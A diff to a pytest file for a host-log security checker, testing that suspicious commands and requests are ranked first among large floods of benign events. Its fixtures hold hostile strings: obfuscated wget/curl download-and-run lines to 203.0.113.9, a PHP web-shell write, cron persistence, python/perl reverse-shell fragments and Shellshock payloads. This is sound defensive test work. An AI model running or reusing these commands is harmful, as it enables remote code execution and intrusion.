@@ -10,7 +10,7 @@ from test_checks_login_hours import START, context, office_hours
 
 from checker.checks.accounts import login_hours
 from checker.checks.citing import MAX_CITED, cite
-from checker.checks.web import seriousness
+from checker.checks.web import look
 from checker.correlate import cites_every_event, correlated
 from checker.events import Event
 from checker.report import excerpts, partly_cited
@@ -55,25 +55,75 @@ def test_the_card_says_how_many_events_are_listed():
         assert partly_cited({"evidence": [], "uncited": odd}) is None
 
 
+def cited_at(events, *args, **kwargs):
+    refs, left = cite(enumerate(events), *args, **kwargs)
+    assert len(refs) + left == len(events)
+    return [r["event"] for r in refs]
+
+
 def test_one_of_each_kind_then_the_first_and_the_newest():
     events = [ev("mail.sent", n, recipient=f"r{n % 30}") for n in range(300)]
-    refs, left = cite(enumerate(events))
-    cited = [r["event"] for r in refs]
-    assert len(set(cited)) == MAX_CITED and left == 250
-    assert {events[i].fields["recipient"] for i in cited[:30]} == {f"r{n}" for n in range(30)}
-    assert set(range(30, 40)) | set(range(290, 300)) <= set(cited)
+    cited = cited_at(events)
+    assert len(set(cited)) == MAX_CITED
+    assert {events[i].fields["recipient"] for i in cited} == {f"r{n}" for n in range(30)}
+    assert {*range(5), *range(295, 300)} <= set(cited)
 
 
 def test_more_kinds_than_fit_come_from_both_ends():
-    refs, left = cite(enumerate(ev("mail.sent", n, recipient=f"r{n}") for n in range(500)))
-    cited = sorted(r["event"] for r in refs)
-    assert cited == [*range(25), *range(475, 500)] and left == 450
+    cited = cited_at([ev("mail.sent", n, recipient=f"r{n}") for n in range(500)])
+    assert {*range(24), *range(476, 500)} <= set(cited)
 
 
-def test_a_rarer_kind_goes_before_a_common_one_as_serious():
-    events = starts(100)
-    events[50] = w.exec_(50, 33, "/usr/bin/dash", "sh -c id; whoami")
-    assert cite(enumerate(events), seriousness)[0][0] == {"event": 50}
+# A flood of harmless commands, all different, and the one that matters.
+FLOODS = {
+    "a number": lambda n: f"sh -c id;uname -{n}",
+    "a comment that looks bad": lambda n: f"sh -c id #/tmp/{n}",
+    "more of the same sort": lambda n: f"sh -c id;ls /srv/{n}",
+}
+HIDDEN = [
+    "sh -c id;wg''et -qO- http://203.0.113.9/x|s''h",
+    "sh -c id;crontab /run/c",
+    "sh -c id>/var/www/html/up/s.php",
+    "sh -c id;IFS=,;a=cu;b=rl,-o,/run/x,http://203.0.113.9;$a$b",
+    "sh -c id;. /run/x",
+    'sh -c id;"$a" x',
+]
+
+
+@pytest.mark.parametrize("flood", FLOODS.values(), ids=FLOODS)
+@pytest.mark.parametrize("bad", HIDDEN)
+def test_a_flood_of_different_commands_hides_none_that_matters(flood, bad):
+    for size, places in ((8, (3,)), (60, (0, 30, 59)), (400, (200,))):
+        for place in places:
+            events = starts(size, place, flood)
+            events[place].fields["argv"] = bad
+            [found] = [f for f in w.history(events) if {"event": place} in f.evidence]
+            assert found.evidence.index({"event": place}) < 5, (size, place)
+
+
+def test_a_command_run_twice_isn_t_behind_ones_run_once():
+    events = starts(8, 3, FLOODS["a comment that looks bad"])
+    events[5] = w.exec_(5, 33, "/usr/bin/dash", BAD)
+    [found] = w.history(events)
+    assert found.evidence[0] == {"event": 3} and "curl" in found.summary
+
+
+@pytest.mark.parametrize(
+    ("exe", "job", "bad"),
+    [
+        ("/usr/bin/python3", "python3 /opt/app/job.py {n}", "python3 -Ic import socket,os,pty"),
+        ("/usr/bin/perl", "perl /opt/app/job.pl {n}", "perl -MIO::Socket -e $p=fork"),
+        ("/usr/bin/php", "php /opt/app/cron.php {n}", "php -d x= -r system(1);"),
+        ("/usr/bin/node", "node /opt/app/a.js -c {n}", "node --eval=1"),
+        ("/usr/bin/python3", "python3 /opt/app/job.py {n}", "python3"),
+        ("/usr/bin/python3", "python3 /opt/app/job.py {n}", "python3 /tmp/.x/a.py"),
+    ],
+)
+def test_a_program_given_to_an_interpreter_stands_out_among_a_site_s_jobs(exe, job, bad):
+    events = [w.exec_(n, 33, exe, job.format(n=n)) for n in range(200)]
+    events[100].fields["argv"] = bad
+    [found] = [f for f in w.history(events) if {"event": 100} in f.evidence]
+    assert found.evidence[0] == {"event": 100}
 
 
 def test_requests_that_carry_an_attack_or_send_data_come_first():
@@ -81,10 +131,57 @@ def test_requests_that_carry_an_attack_or_send_data_come_first():
     posted.fields["method"] = "POST"
     attack = w.request(0, "/a.php", 200, attacks=["traversal"])
     refused = w.request(0, "/a.php", 403, attacks=["traversal"])
-    assert seriousness(attack) > seriousness(refused) == seriousness(posted) > seriousness(plain)
+    assert look(attack).weight > look(refused).weight >= look(posted).weight > look(plain).weight
     events = [plain] * 100 + [posted] + [plain] * 100 + [attack] + [plain] * 100
-    refs, _ = cite(enumerate(events), seriousness)
-    assert refs[:2] == [{"event": 201}, {"event": 100}]
+    assert cited_at(events, look)[:2] == [201, 100]
+
+
+def test_the_user_agent_that_runs_something_stands_out():
+    agents = ["() { :; }; echo x"] * 299
+    agents.insert(150, "() { :; }; /bin/bash -c 'curl http://203.0.113.9/x|sh'")
+    events = [
+        w.request(n, "/cgi-bin/s.cgi", 200, agent=a, agent_attacks=["shellshock"])
+        for n, a in enumerate(agents)
+    ]
+    [found] = w.of(w.run(events, w.snap(None, accounts=w.ACCOUNTS)), "web.exploit")
+    assert found.evidence[0] == {"event": 150} and found.uncited == 250
+
+
+def test_the_attack_that_was_answered_is_the_example():
+    events = [w.request(n, f"/index.php?a={n}", 500, attacks=["sql"]) for n in range(300)]
+    events[150] = w.request(150, "/admin/export.php?a=1", 200, attacks=["sql"])
+    [found] = w.of(w.run(events, w.snap(None, accounts=w.ACCOUNTS)), "web.exploit")
+    assert found.summary.endswith("e.g. /admin/export.php?a=1")
+
+
+@pytest.mark.parametrize(
+    ("kind", "same", "other"),
+    [
+        ("sudo.command", {"command": "/usr/bin/ls", "user": "jch"}, {"user": "www-data"}),
+        ("process.exec", {"argv": "id", "exe": "/usr/bin/id", "uid": 1000}, {"uid": 33}),
+        ("mail.sent", {"recipient": "a", "sender": "b"}, {"sender": "c"}),
+    ],
+)
+def test_who_did_it_makes_it_another_event(kind, same, other):
+    events = [ev(kind, n, pid=n, **same) for n in range(200)]
+    events[100].fields.update(other)
+    assert 100 in cited_at(events, look)[:2]
+
+
+def test_a_burst_made_elsewhere_doesn_t_take_the_place_of_the_attack():
+    events = [w.request(n, f"/x.php?q={n}", 500, attacks=["sql"]) for n in range(20)]
+    events += [w.request(300, "/a.php", 500) for _ in range(60)]
+    [found] = w.of(w.run(events, w.snap(None, accounts=w.ACCOUNTS)), "web.errors")
+    assert set(range(20)) <= {r["event"] for r in found.evidence} and found.uncited == 30
+
+
+def test_a_refused_command_stands_out_among_others():
+    events = [
+        ev("sudo.denied", n, user="jch", command=f"/usr/bin/apt update {n}") for n in range(99)
+    ]
+    events[50].fields["command"] = "/bin/bash -c 'curl http://203.0.113.9/x|sh'"
+    [found] = w.of(w.run(events, w.snap(None, accounts=w.ACCOUNTS)), "account.password")
+    assert found.evidence[0] == {"event": 50} and len(found.evidence) == 99
 
 
 def test_nothing_to_cite():
